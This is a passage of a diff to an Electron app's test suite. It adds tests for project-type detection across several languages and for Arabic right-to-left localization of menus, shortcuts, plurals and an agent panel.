+    sure('e2e rails', await fixture({ Gemfile: "source 'https://rubygems.org'\ngem 'rails'\n", 'bin/rails': '#!/usr/bin/env ruby\n', 'config.ru': 'run Rails.application\n' }), 'bundle install', 'bin/rails server')
+    guessed('e2e rack', await fixture({ Gemfile: "gem 'sinatra'\n", 'config.ru': 'run App\n' }), 'bundle exec rackup')
+    const pom = (inner) => '<project><modelVersion>4.0.0</modelVersion>' + inner + '</project>'
+    sure('e2e spring maven', await fixture({ 'pom.xml': pom('<build><plugins><plugin><groupId>org.springframework.boot</groupId><artifactId>spring-boot-maven-plugin</artifactId></plugin></plugins></build>'), mvnw: '#!/bin/sh\n' }), './mvnw compile', './mvnw spring-boot:run')
+    guessed('e2e spring maven (dependency only)', await fixture({ 'pom.xml': pom('<!-- <artifactId>spring-boot-maven-plugin</artifactId> --><dependencies><dependency><artifactId>spring-boot-starter-web</artifactId></dependency></dependencies>') }), 'mvn spring-boot:run')
+    noStart('e2e plain maven', await fixture({ 'pom.xml': pom('<artifactId>lib</artifactId>') }))
+    sure('e2e spring gradle', await fixture({ 'build.gradle': "plugins {\n  id 'java'\n  id 'org.springframework.boot' version '3.3.0'\n}\n", gradlew: '#!/bin/sh\n' }), './gradlew build', './gradlew bootRun')
+    guessed('e2e spring gradle (apply false)', await fixture({ 'build.gradle.kts': 'plugins {\n  id("org.springframework.boot") version "3.3.0" apply false\n}\n' }), 'gradle bootRun')
+    sure('e2e gradle application', await fixture({ 'build.gradle.kts': 'plugins {\n  application\n}\n' }), 'gradle build', 'gradle run')
+    noStart('e2e plain gradle', await fixture({ 'build.gradle': "plugins {\n  id 'java-library'\n}\n// id 'application'\n" }))
+    sure('e2e dotnet', await fixture({ 'App.csproj': '<Project Sdk="Microsoft.NET.Sdk"><PropertyGroup><OutputType>Exe</OutputType></PropertyGroup></Project>' }), 'dotnet restore', 'dotnet run')
+    sure('e2e dotnet sln', await fixture({ 'All.sln': '\n', 'Api/Api.csproj': '<Project Sdk="Microsoft.NET.Sdk.Web"></Project>', 'Core/Core.csproj': '<Project Sdk="Microsoft.NET.Sdk"></Project>' }), 'dotnet restore', 'dotnet run --project Api/Api.csproj')
+    noStart('e2e dotnet lib', await fixture({ 'Lib.csproj': '<Project Sdk="Microsoft.NET.Sdk"><!-- <OutputType>Exe</OutputType> --></Project>' }))
+    // ── Review regressions (each reproduced as a false "sure" / dead command before the fix) ──
+    // A Go library with a `//go:build ignore` generator (package main) is NOT a runnable program.
+    noStart('e2e go ignore-tagged generator', await fixture({ 'go.mod': 'module x\n', 'lib.go': 'package x\n', 'gen.go': '//go:build ignore\n\npackage main\n\nfunc main() {}\n' }))
+    sure('e2e go ordinary build tag', await fixture({ 'go.mod': 'module x\n', 'main.go': '//go:build linux || darwin\n\n' + goMain }), 'go mod download', 'go run .')
+    // A package with src/main.rs AND a [[bin]] elsewhere has two programs → plain `cargo run` is a guess.
+    guessed('e2e rust extra [[bin]]', await fixture({ 'Cargo.toml': '[package]\nname = "x"\n[[bin]]\nname = "tool"\npath = "tools/t.rs"\n', 'src/main.rs': 'fn main() {}\n', 'tools/t.rs': 'fn main() {}\n' }), 'cargo run')
+    sure('e2e rust [[bin]] naming src/main.rs', await fixture({ 'Cargo.toml': '[package]\nname = "x"\n[[bin]]\nname = "y"\npath = "src/main.rs"\n', 'src/main.rs': 'fn main() {}\n' }), 'cargo build', 'cargo run')
+    // A Maven parent/aggregator pom (plugin only under <pluginManagement>) can't run spring-boot:run itself.
+    guessed('e2e maven aggregator', await fixture({ 'pom.xml': pom('<packaging>pom</packaging><modules><module>api</module></modules><build><pluginManagement><plugins><plugin><artifactId>spring-boot-maven-plugin</artifactId></plugin></plugins></pluginManagement></build>') }), 'mvn spring-boot:run')
+    guessed('e2e maven aggregator with the plugin switched on', await fixture({ 'pom.xml': pom('<packaging>pom</packaging><modules><module>api</module></modules><build><plugins><plugin><artifactId>spring-boot-maven-plugin</artifactId></plugin></plugins></build>') }), 'mvn spring-boot:run')
+    guessed('e2e maven pluginManagement only', await fixture({ 'pom.xml': pom('<build><pluginManagement><plugins><plugin><artifactId>spring-boot-maven-plugin</artifactId></plugin></plugins></pluginManagement></build>') }), 'mvn spring-boot:run')
+    // Only the wrapper this platform can run counts: a repo with just the other platform's wrapper uses plain mvn.
+    const springPlugin = pom('<build><plugins><plugin><artifactId>spring-boot-maven-plugin</artifactId></plugin></plugins></build>')
+    sure('e2e wrong-platform wrapper', await fixture({ 'pom.xml': springPlugin, [process.platform === 'win32' ? 'mvnw' : 'mvnw.cmd']: '\n' }), 'mvn compile', 'mvn spring-boot:run')
+    sure('e2e gradle application + trailing comment', await fixture({ 'build.gradle': "plugins {\n  id 'application' // run it\n}\n" }), 'gradle build', 'gradle run')
+    // The usual .NET layout: projects two folders deep, found through the solution file.
+    const slnText = 'Project("{FAE04EC0}") = "Api", "src\\Api\\Api.csproj", "{1}"\nEndProject\nProject("{FAE04EC0}") = "Core", "src\\Core\\Core.csproj", "{2}"\nEndProject\nProject("{FAE04EC0}") = "Gone", "..\\out\\Gone.csproj", "{3}"\nEndProject\n'
+    sure('e2e dotnet sln → nested projects', await fixture({ 'App.sln': slnText, 'src/Api/Api.csproj': '<Project Sdk="Microsoft.NET.Sdk.Web"></Project>', 'src/Core/Core.csproj': '<Project Sdk="Microsoft.NET.Sdk"></Project>' }), 'dotnet restore', 'dotnet run --project src/Api/Api.csproj')
+    const slnDead = await fixture({ 'App.sln': 'Project("{X}") = "Api", "..\\elsewhere\\Api.csproj", "{1}"\n' })
+    noStart('e2e dotnet sln with no findable project', slnDead)
+    if (cmds(slnDead).some((c) => /dotnet run/.test(c))) throw new Error('a solution with no project must not offer dotnet run: ' + JSON.stringify(slnDead.steps))
+    sure('e2e dotnet sln beside a root project', await fixture({ 'App.sln': '\n', 'App.csproj': "<Project Sdk='Microsoft.NET.Sdk.Web'></Project>" }), 'dotnet restore App.sln', 'dotnet run')
+    sure('e2e dotnet project only in a subfolder', await fixture({ 'Api/Api.csproj': '<Project><Sdk Name="Microsoft.NET.Sdk.Web" /></Project>' }), 'dotnet restore Api/Api.csproj', 'dotnet run --project Api/Api.csproj')
+    // FOLDERS that merely have manifest-like names are not manifests.
+    const dirsLive = await fixture({ 'App.csproj/x': '', 'go.mod/x': '', 'pom.xml/x': '', 'compose.yaml/x': '' })
+    if (dirsLive.steps.length !== 1 || !/^Couldn't detect/.test(dirsLive.steps[0].title)) throw new Error('folders named like manifests must stay undetected: ' + JSON.stringify(dirsLive))
+    // A Go app with a helper main.py (no Python manifest) is a Go app; a Jekyll site is a hedged guess.
+    sure('e2e go + stray main.py', await fixture({ 'go.mod': 'module x\n', 'main.go': goMain, 'main.py': 'print(1)\n' }), 'go mod download', 'go run .')
+    guessed('e2e jekyll', await fixture({ Gemfile: "gem 'jekyll'\n", '_config.yml': 'title: x\n', 'index.html': '---\n---\n<html></html>' }), 'bundle exec jekyll serve')
+    guessed('e2e rack with a commented-out jekyll', await fixture({ Gemfile: "gem 'sinatra'\n# gem 'jekyll'\n", '_config.yml': 'x: 1\n', 'config.ru': 'run App\n' }), 'bundle exec rackup')
+    const compLive = await fixture({ 'compose.yaml': 'services:\n  web:\n    image: nginx\n' })
+    if (!startOf(compLive) || startOf(compLive).command !== 'docker compose up' || compLive.ready === 'ready') throw new Error('e2e compose-only wrong: ' + JSON.stringify(compLive))
+    // e2e mixed: a Laravel app with a front-end package.json stays Node-primary.
+    const mixedLive = await fixture({ 'package.json': JSON.stringify({ scripts: { dev: 'vite' }, dependencies: {} }), 'package-lock.json': '{}', 'composer.json': '{}', artisan: '<?php\n', 'docker-compose.yml': 'services: {}\n' })
+    const mixedCmds = cmds(mixedLive)
+    if (!mixedCmds.includes('npm run dev') || mixedCmds.includes('composer install') || mixedCmds.includes('php artisan serve') || mixedCmds.includes('docker compose up')) throw new Error('e2e mixed must stay Node-primary: ' + JSON.stringify(mixedLive))
+    if (!mixedLive.steps.some((s) => /also has PHP/.test(s.title) && !s.command)) throw new Error('e2e mixed needs the PHP note: ' + JSON.stringify(mixedLive.steps))
+    // e2e unknown: a folder of unrelated files is still "couldn't detect".
+    const unkLive = await fixture({ 'notes.txt': 'hello\n', 'Makefile': 'all:\n' })
+    if (unkLive.ready === 'ready' || !/^Couldn't detect/.test(unkLive.steps[0].title)) throw new Error('e2e unknown must stay undetected: ' + JSON.stringify(unkLive))
+    return 'go(root/cmd/several/lib) rust(bin/workspace/lib) php(laravel/guess) ruby(rails/rack) java(maven+gradle spring plugin vs mentioned, wrapper) .net(root/sln/several/lib) compose-only; guess≠green; no toolchain claims; node+python primary kept; ' + n + ' e2e fixtures'
   })
 
   await step('App Passport: built-with/starts-at/stores + handoff (names-only) + settings checkup + typo hint', async () => {
@@ -5052,6 +5674,28 @@ process.stdin.on('data', (chunk) => {
     return 'builder menu drops Terminal/Selection + every code command, keeps Open Project, no stranded separators, fully reversible'
   })
 
+  await step('Menu: Arabic has the same items, shortcuts and order as English, and switches back unchanged', async () => {
+    const { Menu } = require('electron')
+    const menuMod = require(path.join(WORKDIR, 'main', 'menu.js'))
+    const flat = (items) => items.flatMap((i) => [i, ...(i.submenu ? flat(i.submenu.items) : [])])
+    const read = () => flat(Menu.getApplicationMenu()?.items ?? []).filter((i) => i.type !== 'separator')
+    const shape = (list) => JSON.stringify(list.map((i) => [i.role ?? null, i.accelerator ?? null, i.enabled, i.type]))
+    menuMod.setMenuState({ mode: 'developer', hasProject: true, locale: 'en' })
+    const en = read()
+    menuMod.setMenuState({ locale: 'ar' })
+    const ar = read()
+    if (shape(en) !== shape(ar)) throw new Error('the Arabic menu differs in more than its words')
+    const left = ar.map((i) => i.label).filter((l) => !/[\u0600-\u06FF]/.test(l) && l !== 'ATOMIC Studio')
+    if (left.length) throw new Error('still English in the Arabic menu: ' + left.join(', '))
+    menuMod.setMenuState({ hasProject: true })
+    if (!/[\u0600-\u06FF]/.test(read()[1].label)) throw new Error('a state push without a language must keep the language')
+    menuMod.setMenuState({ locale: 'xx' })
+    if (!/[\u0600-\u06FF]/.test(read()[1].label)) throw new Error('an unknown language must be ignored')
+    menuMod.setMenuState({ locale: 'en' })
+    if (JSON.stringify(read().map((i) => i.label)) !== JSON.stringify(en.map((i) => i.label))) throw new Error('English did not come back')
+    return `${ar.length} items translated, same shortcuts and order`
+  })
+
   await step('Mode: the choice persists, survives a corrupt file, and STUDIO_MODE overrides for a run', async () => {
     const modeMod = require(path.join(WORKDIR, 'main', 'mode.js'))
     const file = path.join(app.getPath('userData'), 'mode.json')
@@ -5874,6 +6518,1226 @@ process.stdin.on('data', (chunk) => {
       policyMod.resetPolicyCache()
     }
     return 'managed create goes to POST /v1/repos with a bearer token, uses the server’s URL verbatim, and never touches ssh'
+  })
+
+  // ---------- Arabic polish: shortcuts stay left-to-right, and the dictionaries stay in step ----------
+  await step('arabic: every English wording key has an Arabic translation (and the empty editor screen is covered)', () => {
+    const { en } = require(path.join(WORKDIR, 'rtl', 'i18n', 'locales', 'en.js'))
+    const { ar } = require(path.join(WORKDIR, 'rtl', 'i18n', 'locales', 'ar.js'))
+    const flat = (o, pre = '', out = {}) => {
+      for (const [k, v] of Object.entries(o || {})) {
+        if (v && typeof v === 'object') flat(v, pre ? `${pre}.${k}` : k, out)
+        else out[pre ? `${pre}.${k}` : k] = v
+      }
+      return out
+    }
+    // Names and pure layout patterns that are deliberately the same in both languages.
+    const brand = new Set(['welcome.title', 'common.english', 'topBar.withShortcut', 'agent.health.git'])
+    // A group with an "other" entry is a counted sentence. English has two forms (one/other); Arabic
+    // has up to six, so Arabic may ADD zero/two/few/many inside such a group — and nowhere else — and
+    // may leave out any form except "other" (a missing form falls back to its own "other").
+    const pluralGroups = (e) => new Set(Object.keys(e).filter((k) => k.endsWith('.other')).map((k) => k.slice(0, -'.other'.length)))
+    const parity = (e, a) => {
+      const groups = pluralGroups(e)
+      const pluralForm = (k) => {
+        const m = /^(.*)\.(zero|one|two|few|many|other)$/.exec(k)
+        return m && groups.has(m[1]) ? m[2] : null
+      }
+      const bad = []
+      for (const k of Object.keys(e)) {
+        const form = pluralForm(k)
+        if (form && form !== 'other' && !(k in a)) continue
+        if (typeof a[k] !== 'string' || !a[k].trim()) bad.push(`missing in Arabic: ${k}`)
+        else if (!brand.has(k) && !/[\u0600-\u06FF]/.test(a[k])) bad.push(`left in English: ${k}`)
+      }
+      for (const k of Object.keys(a)) {
+        if (k in e) continue
+        if (!pluralForm(k)) bad.push(`Arabic-only key: ${k}`)
+        else if (typeof a[k] !== 'string' || !/[\u0600-\u06FF]/.test(a[k])) bad.push(`Arabic plural form is not Arabic: ${k}`)
+      }
+      return bad
+    }
+    const e = flat(en)
+    const a = flat(ar)
+    const bad = parity(e, a)
+    if (bad.length) throw new Error(bad.join('; '))
+    // The rule must still bite now that it tolerates plural forms: run it on a pair broken four ways.
+    {
+      const broken = parity(
+        flat({ files: { one: 'x', other: 'xs' }, b: 'B', c: 'C' }),
+        flat({ files: { two: 'اثنان', few: 'few' }, b: 'B', stray: { two: 'زائد' } })
+      ).join('; ')
+      for (const must of ['missing in Arabic: files.other', 'missing in Arabic: c', 'left in English: b', 'Arabic-only key: stray.two', 'Arabic plural form is not Arabic: files.few']) {
+        if (!broken.includes(must)) throw new Error(`the parity rule no longer reports "${must}" (got: ${broken})`)
+      }
+      if (broken.includes('files.one') || broken.includes('files.two')) throw new Error(`the parity rule rejects a legitimate Arabic plural form: ${broken}`)
+    }
+    const groups = pluralGroups(e)
+    if (groups.size < 10) throw new Error(`only ${groups.size} counted sentences found — the Builder surface lost its plural forms`)
+    // The Builder Mode surface: top bar, status bar, mode invite, agent dock. If a section is dropped
+    // from the dictionaries the screen silently goes back to English, so name them here.
+    for (const k of [
+      'topBar.openProject', 'topBar.labels.builder.runPreview', 'topBar.labels.builder.undo', 'topBar.labels.builder.tools',
+      'statusBar.preview.stopped', 'statusBar.ai.label', 'statusBar.agent.working', 'statusBar.mode.builder', 'statusBar.airGapped', 'statusBar.onlineAi',
+      'modeInvite.newHere', 'modeInvite.tryBuilder', 'modeInvite.keepDeveloper', 'toasts.modeBuilder', 'toasts.reverted',
+      'agent.input.placeholder', 'agent.input.start', 'agent.input.queue', 'agent.input.stop', 'agent.newChat', 'agent.mode.plan.label', 'agent.mode.build.label',
+      'agent.diff.apply', 'agent.diff.reject', 'agent.diff.applyAll', 'agent.diff.rejectAll', 'agent.hero.idle', 'agent.chat.empty', 'agent.timeline.empty',
+      'agent.safety.blind', 'agent.safety.secret', 'agent.safety.entryPoint', 'agent.safety.lowImpact', 'agent.toast.queued', 'agent.toast.rolledBack'
+    ]) {
+      if (!(k in e)) throw new Error(`the Builder Mode surface lost its wording key ${k}`)
+    }
+    for (const k of ['editorEmpty.openAgent', 'editorEmpty.showCommands', 'editorEmpty.toggleTerminal', 'editorEmpty.terminalNeedsProject', 'editorEmpty.regionLabel']) {
+      if (!(k in e)) throw new Error(`the empty editor screen lost its wording key ${k}`)
+    }
+    return `${Object.keys(e).length} keys, all translated; empty editor screen has 5`
+  })
+
+  await step('arabic: a shortcut is drawn ⌘ then O inside right-to-left text — measured in a real page', async () => {
+    const keys = require(path.join(WORKDIR, 'rtl', 'keys.js'))
+    const label = keys.key('O')
+    if (!label.startsWith('\u2066') || !label.endsWith('\u2069')) throw new Error('key() no longer wraps its label in a left-to-right isolate')
+    if (keys.ltr(label) !== label) throw new Error('ltr() must not nest when applied twice')
+    const inner = label.slice(1, -1)
+    if (inner !== '⌘O' && inner !== 'Ctrl+O') throw new Error(`key('O') reads "${inner}"`)
+
+    // Pixels, not string checks: lay the text out in Chromium and compare where ⌘ and O land.
+    //  raw   — the old behaviour; must come out REVERSED, or this test proves nothing.
+    //  src   — the same text through keys.ts `ltr()`; fixed with no CSS and no attribute at all.
+    //  css   — a bare key-cap element relying only on the rule in styles.css.
+    const { BrowserWindow } = require('electron')
+    app.on('window-all-closed', () => {}) // closing the probe window must not quit the suite
+    const page = path.join(WORKDIR, 'rtl', 'probe.html')
+    const css = path.join(SRC, 'renderer', 'src', 'styles.css')
+    fs.writeFileSync(
+      page,
+      `<!doctype html><meta charset="utf-8"><link rel="stylesheet" href="${require('node:url').pathToFileURL(css).href}">` +
+        `<div dir="rtl" style="font:20px Menlo,monospace;width:600px">` +
+        `<p>افتح مشروعاً <span id="raw">⌘O</span></p>` +
+        `<p>افتح مشروعاً <span id="src">${keys.ltr('⌘O')}</span></p>` +
+        `<p>افتح مشروعاً <span id="css" class="welcome-card-hint">⌘O</span></p>` +
+        `<p>افتح مشروعاً <span id="ees" class="ees-keys">⌘O</span></p>` +
+        `<p>افتح مشروعاً <span id="pal" class="palette-hint">⌘O</span></p>` +
+        `<p>افتح مشروعاً <kbd id="kbd">⌘O</kbd></p></div>`
+    )
+    const win = new BrowserWindow({ show: false, width: 800, height: 600, webPreferences: { sandbox: true, contextIsolation: true } })
+    try {
+      await win.loadFile(page)
+      const pos = await win.webContents.executeJavaScript(`(() => {
+        const out = {}
+        for (const id of ['raw', 'src', 'css', 'ees', 'pal', 'kbd']) {
+          const node = document.getElementById(id).firstChild
+          const x = (ch) => { const i = node.data.indexOf(ch); const r = document.createRange(); r.setStart(node, i); r.setEnd(node, i + 1); return r.getBoundingClientRect().left }
+          out[id] = { cmd: x('⌘'), o: x('O') }
+        }
+        return out
+      })()`)
+      if (!(pos.raw.cmd > pos.raw.o)) throw new Error(`the unprotected sample did not reverse (⌘ at ${pos.raw.cmd}, O at ${pos.raw.o}) — the probe is not reproducing the bug`)
+      for (const id of ['src', 'css', 'ees', 'pal', 'kbd']) {
+        if (!(pos[id].cmd < pos[id].o)) throw new Error(`"${id}" is still reversed in right-to-left text: ⌘ at ${pos[id].cmd}, O at ${pos[id].o}`)
+      }
+      return 'unprotected text reverses to "O⌘"; keys.ts label, .welcome-card-hint, .ees-keys, .palette-hint and <kbd> all draw "⌘O"'
+    } finally {
+      win.destroy()
+    }
+  })
+
+  // ---------- Arabic: the Builder Mode surface (top bar, status bar, mode invite, agent dock) ----------
+  await step('arabic builder: counted wording picks the right Arabic plural, blanks fill once, paths stay left-to-right', () => {
+    const core = require(path.join(WORKDIR, 'arabic', 'i18n', 'core.js'))
+    const arT = core.makeTranslator('ar')
+    const enT = core.makeTranslator('en')
+    // Arabic has six plural forms. 1 → singular, 2 → dual, 3–10, 11–99, 100+.
+    const want = { 1: 'ملف واحد', 2: 'ملفان', 3: '3 ملفات', 10: '10 ملفات', 11: '11 ملفاً', 99: '99 ملفاً', 100: '100 ملف' }
+    for (const [n, text] of Object.entries(want)) {
+      const got = arT.tn('count.files', Number(n))
+      if (got !== text) throw new Error(`${n} files reads "${got}" in Arabic, expected "${text}"`)
+    }
+    if (enT.tn('count.files', 1) !== '1 file' || enT.tn('count.files', 2) !== '2 files' || enT.tn('count.files', 0) !== '0 files') throw new Error('English plural broke')
+    // A form the Arabic dictionary leaves out must fall back to its own "other", never to English.
+    const rep = arT.tn('agent.timeline.repeated.read_file', 40)
+    if (!/[\u0600-\u06FF]/.test(rep) || !rep.includes('40')) throw new Error(`a missing plural form fell out of Arabic: "${rep}"`)
+    // Blanks are filled in one pass: a file literally named "{n}.tsx" must not be re-read as a blank.
+    if (core.format('Added {path} ({n})', { path: '{n}.tsx', n: 2 }) !== 'Added {n}.tsx (2)') throw new Error('a value containing braces was substituted twice')
+    if (core.format('{missing} stays', { other: 1 }) !== '{missing} stays') throw new Error('an unfilled blank must stay visible, not vanish')
+    // A path inside an Arabic sentence is isolated (so ".env" is not drawn "env."); English is untouched.
+    if (arT.ltr('.env') !== '\u2066.env\u2069') throw new Error('a path is not pinned left-to-right in Arabic')
+    if (enT.ltr('.env') !== '.env') throw new Error('English text gained invisible characters')
+    // An unknown key shows itself rather than throwing.
+    if (arT.t('no.such.key') !== 'no.such.key' || arT.tn('no.such.group', 3) !== 'no.such.group') throw new Error('unknown key handling changed')
+    return 'ملف واحد / ملفان / 3 ملفات / 11 ملفاً / 100 ملف; one-pass blanks; ".env" isolated in Arabic only'
+  })
+
+  await step('arabic builder: the English dictionary says exactly what the shared mode table and the agent view-model say', () => {
+    const core = require(path.join(WORKDIR, 'arabic', 'i18n', 'core.js'))
+    const derive = require(path.join(WORKDIR, 'arabic', 'components', 'agent-panel', 'derive.js'))
+    const mode = require(path.join(WORKDIR, 'shared', 'mode.js'))
+    const enT = core.makeTranslator('en')
+    const eq = (what, got, expected) => {
+      if (got !== expected) throw new Error(`${what}: the dictionary says ${JSON.stringify(got)} but the app says ${JSON.stringify(expected)}`)
+    }
+    // shared/mode.ts is still what the native menu reads; the top bar now reads the dictionary.
+    for (const m of ['builder', 'developer']) {
+      const labels = mode.modeSurface(m).labels
+      for (const k of ['tools', 'runPreview', 'stopPreview', 'undo']) eq(`${m} ${k}`, enT.t(`topBar.labels.${m}.${k}`), labels[k])
+      eq(`${m} chip`, enT.t(`statusBar.mode.${m}`), `${mode.describeMode(m).title} mode`)
+      eq(`${m} toast`, enT.t(m === 'builder' ? 'toasts.modeBuilder' : 'toasts.modeDeveloper'), mode.modeSwitchNote(m))
+    }
+    eq('invite tagline', enT.t('modeInvite.builderTagline'), mode.describeMode('builder').tagline)
+    for (const n of [1, 2, 7]) eq(`carry-over ${n}`, enT.tn('toasts.unsavedCarryOver', n), mode.unsavedCarryOverNote(n))
+
+    // derive.ts keeps its own English for callers with no translator; with the English translator
+    // it must produce the same view-model, character for character.
+    const edit = (o) => ({ id: 'e1', path: 'src/app.js', isNew: false, added: 3, removed: 1, diff: [], confidence: 82, readBeforeWrite: true, sizeRatio: 0.1, ...o })
+    const staged = [edit(), edit({ id: 'e2', path: '.env', isNew: true }), edit({ id: 'e3', readBeforeWrite: false, sizeRatio: 2 }), edit({ id: 'e4', readBeforeWrite: false, sizeRatio: 0.5 })]
+    const applied = [
+      { edit: edit(), verify: { ok: true, path: 'src/app.js' } },
+      { edit: edit({ id: 'e2', isNew: true, path: 'n.ts' }), verify: { ok: false, path: 'n.ts', error: 'Unexpected token' } },
+      { edit: edit({ id: 'e5' }), verify: { ok: false, path: 'x' } },
+      { edit: edit({ id: 'e6' }) }
+    ]
+    const same = (what, plain, spoken) => {
+      if (JSON.stringify(plain) !== JSON.stringify(spoken)) throw new Error(`${what} drifted:\n  built-in: ${JSON.stringify(plain)}\n  dictionary: ${JSON.stringify(spoken)}`)
+    }
+    for (const c of [0, 1, 2, 5]) {
+      const inp = { stagedCount: c, secrets: { a: { count: c } }, hasBlockedCommand: c > 1, latestVerify: c ? { ok: c === 1 } : null }
+      same(`attention(${c})`, derive.deriveAttention(inp), derive.deriveAttention(inp, enT))
+    }
+    const msgs = [{ id: 1, role: 'assistant', text: 'x'.repeat(500) }, { id: 2, role: 'assistant', text: '\n' + 'y'.repeat(500) }]
+    same('artifacts', derive.deriveArtifacts(msgs, applied), derive.deriveArtifacts(msgs, applied, enT))
+    same('artifacts(1)', derive.deriveArtifacts([], applied.slice(0, 1)), derive.deriveArtifacts([], applied.slice(0, 1), enT))
+    same('activity', derive.deriveActivity(applied), derive.deriveActivity(applied, enT))
+    same('diff rows', derive.deriveDiffFiles(staged), derive.deriveDiffFiles(staged, enT))
+    same('untitled', derive.truncateTitle(''), derive.truncateTitle('', 60, enT))
+    const healths = [
+      { running: false, queued: 0, verify: null, devServer: null, git: null, hasBlockedCommand: false },
+      { running: true, queued: 2, verify: { ok: true }, devServer: { status: 'running' }, git: { isRepo: true, branch: 'main', changes: [1, 2] }, hasBlockedCommand: true },
+      { running: true, queued: 1, verify: { ok: false }, devServer: { status: 'starting' }, git: { isRepo: true, branch: 'main', changes: [] }, hasBlockedCommand: true },
+      { running: false, queued: 0, verify: { ok: false }, devServer: { status: 'error' }, git: null, hasBlockedCommand: false },
+      { running: false, queued: 0, verify: null, devServer: { status: 'stopped' }, git: null, hasBlockedCommand: false }
+    ]
+    for (const h of healths) same('health', derive.deriveHealth(h), derive.deriveHealth(h, enT))
+
+    // And in Arabic the same view-model must not leak one English sentence.
+    const arT = core.makeTranslator('ar')
+    const spoken = [
+      ...derive.deriveAttention({ stagedCount: 3, secrets: { a: { count: 1 } }, hasBlockedCommand: true, latestVerify: { ok: false } }, arT).map((x) => x.text),
+      ...derive.deriveActivity(applied.slice(0, 1), arT).map((x) => x.text),
+      ...derive.deriveDiffFiles(staged, arT).map((x) => x.confidenceBasis),
+      ...derive.deriveHealth(healths[1], arT).flatMap((r) => (r.label === 'Git' ? [r.value] : [r.label, r.value])),
+      derive.deriveArtifacts([], applied.slice(0, 1), arT)[0].title,
+      derive.deriveArtifacts([], applied.slice(0, 1), arT)[0].summary,
+      derive.truncateTitle('', 60, arT)
+    ]
+    for (const s of spoken) {
+      if (!/[\u0600-\u06FF]/.test(s)) throw new Error(`the Arabic view-model still says "${s}"`)
+      const stripped = s.replace(/\u2066[^\u2069]*\u2069/g, '') // paths and branch names are data, not wording
+      if (/[A-Za-z]{3,}/.test(stripped)) throw new Error(`English words left in the Arabic view-model: "${s}"`)
+    }
+    if (!derive.deriveActivity(applied.slice(0, 1), arT)[0].text.includes('\u2066src/app.js\u2069')) throw new Error('the file path in an Arabic activity row is not pinned left-to-right')
+    return `mode labels, chips, toasts and ${healths.length + 10} view-models identical in English; ${spoken.length} Arabic sentences with no English left`
+  })
+
+  await step('arabic builder: the agent dock RENDERS in Arabic (right-to-left) and is unchanged in English', () => {
+    const ui = require(path.join(WORKDIR, 'arabic-ui', 'entry.js'))
+    const h = ui.React.createElement
+    const html = (C, props) => ui.renderToStaticMarkup(h(C, props))
+    const edit = (o) => ({ id: 'e1', path: 'src/app.js', isNew: false, added: 3, removed: 1, diff: [{ kind: 'add', text: 'x' }], confidence: 82, readBeforeWrite: false, sizeRatio: 0.1, ...o })
+    const blast = { 'src/app.js': { band: 'medium', reach: 3, dependents: 3, isEntry: false, summary: 's' }, 'b.ts': { band: 'low', reach: 0, dependents: 0, isEntry: true, summary: 's' } }
+    const secrets = { 'src/app.js': { count: 1, severity: 'high', message: 'm' } }
+    const noop = () => {}
+    const screens = (lang) => {
+      ui.setLocale(lang)
+      const tr = ui.translator(lang)
+      try {
+        return {
+          panel: html(ui.AgentPanel, { projectPath: '/tmp/proj', providerId: 'a', model: '', providers: [{ id: 'a', label: 'A' }], onApplied: noop, onProblems: noop, seed: null }),
+          busyInput: html(ui.AgentInput, { value: 'x', busy: true, onChange: noop, onSend: noop, onStop: noop }),
+          planHeader: html(ui.AgentHeader, { busy: true, title: tr.t('agent.title'), mode: 'plan', startedAt: null, onModeChange: noop, onNewChat: noop }),
+          diff: html(ui.DiffPreview, {
+            files: ui.deriveDiffFiles([edit()], tr),
+            applied: ui.deriveAppliedFiles([{ edit: edit({ id: 'e2', path: 'b.ts' }), verify: { ok: true, path: 'b.ts' } }]),
+            blast, config: {}, secrets, onApply: noop, onReject: noop
+          }),
+          hero: html(ui.MissionHero, { objective: 'x', phase: 'Building', progress: 0.5, running: true, currentTask: null, currentFile: '.env', filesChanged: 2, confidence: 70 }),
+          timeline: html(ui.ExecutionTimeline, { steps: [{ id: 1, tool: 'read_file', detail: '.env', ok: true, active: false, ts: 1, count: 1 }, { id: 2, tool: 'run_command', detail: 'a, b, c', ok: true, active: false, ts: 2, count: 3 }], busy: false, startedAt: 0 })
+        }
+      } finally {
+        ui.setLocale('en')
+      }
+    }
+    const en = screens('en')
+    const ar = screens('ar')
+
+    // [screen, English wording, Arabic wording] — each English string must be on the English screen
+    // and gone from the Arabic one; each Arabic string must be on the Arabic screen.
+    const pairs = [
+      ['panel', 'placeholder="Describe what to build…"', 'placeholder="صِف ما تريد بناءه…"'],
+      ['panel', '>Start<', '>ابدأ<'],
+      ['panel', '>Stop<', '>إيقاف<'],
+      ['panel', '＋ New', '＋ جديد'],
+      ['panel', 'accept edits on', 'قبول التعديلات مفعّل'],
+      ['panel', 'No active mission — describe what you want built below.', 'لا توجد مهمة جارية'],
+      ['panel', 'Execution steps will appear here as the agent works.', 'خطوات التنفيذ ستظهر هنا'],
+      ['panel', 'Workspace Health', 'حالة بيئة العمل'],
+      ['panel', 'Diff Preview', 'معاينة التغييرات'],
+      ['panel', 'No checks yet', 'لا فحوصات بعد'],
+      ['busyInput', '>Queue<', '>أضف للانتظار<'],
+      ['planHeader', 'plan mode on', 'وضع التخطيط مفعّل'],
+      ['planHeader', '>Running', '>يعمل'],
+      ['diff', 'Apply all', 'تطبيق الكل'],
+      ['diff', 'Reject all', 'رفض الكل'],
+      ['diff', '>Apply<', '>تطبيق<'],
+      ['diff', '>Reject<', '>رفض<'],
+      ['diff', 'didn&#x27;t read first', 'عُدّل دون قراءته أولاً'],
+      ['diff', 'possible secret — held for review', 'سرّ محتمل — محجوز للمراجعة'],
+      ['diff', '3 files depend on it', '3 ملفات تعتمد عليه'],
+      ['diff', 'entry point', 'نقطة دخول التطبيق'],
+      ['diff', 'surgical change', 'تغيير دقيق'],
+      ['diff', 'Proposed changes (1)', 'تغييرات مقترحة (1)'],
+      ['hero', '>Building<', '>يبني<'],
+      ['hero', '2 files', 'ملفان'],
+      ['timeline', 'Read .env', 'تمت قراءة \u2066.env\u2069'],
+      ['timeline', 'Ran 3 times', 'تم التشغيل 3 مرات']
+    ]
+    for (const [screen, english, arabic] of pairs) {
+      if (!en[screen].includes(english)) throw new Error(`English ${screen} lost "${english}" — the English screen must not change`)
+      if (ar[screen].includes(english)) throw new Error(`Arabic ${screen} still shows English "${english}"`)
+      if (!ar[screen].includes(arabic)) throw new Error(`Arabic ${screen} does not show "${arabic}"`)
+    }
+    for (const [name, markup] of Object.entries(en)) if (/[\u0600-\u06FF]/.test(markup)) throw new Error(`Arabic leaked into the English ${name}`)
